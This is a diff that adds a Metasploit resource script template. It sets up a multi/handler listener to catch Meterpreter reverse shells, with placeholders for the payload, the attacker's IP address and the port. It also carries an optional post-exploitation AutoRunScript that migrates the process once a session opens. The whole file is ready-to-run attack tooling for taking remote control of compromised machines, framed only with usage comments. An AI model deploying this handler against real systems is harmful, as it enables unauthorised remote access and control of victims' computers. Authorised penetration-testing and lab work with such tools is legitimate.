@@ -1,0 +1,19 @@
+# Metasploit Resource Script - Reverse Shell Template
+# Usage: msfconsole -r reverse_shell_template.rc
+#
+# FILL IN THE FOLLOWING PLACEHOLDERS:
+# {{PAYLOAD}} - Payload type (e.g., windows/meterpreter/reverse_tcp, linux/x86/meterpreter/reverse_tcp)
+# {{LHOST}} - Your local IP address (attacker machine)
+# {{LPORT}} - Your local port to listen on (e.g., 4444)
+
+use exploit/multi/handler
+set PAYLOAD {{PAYLOAD}}
+set LHOST {{LHOST}}
+set LPORT {{LPORT}}
+set ExitOnSession false
+exploit -j -z
+
+# Optional: Set up autorun commands when session opens
+# set AutoRunScript post/windows/manage/migrate
+
+# Note: The -j flag runs exploit as a job, -z flag doesn't interact with session
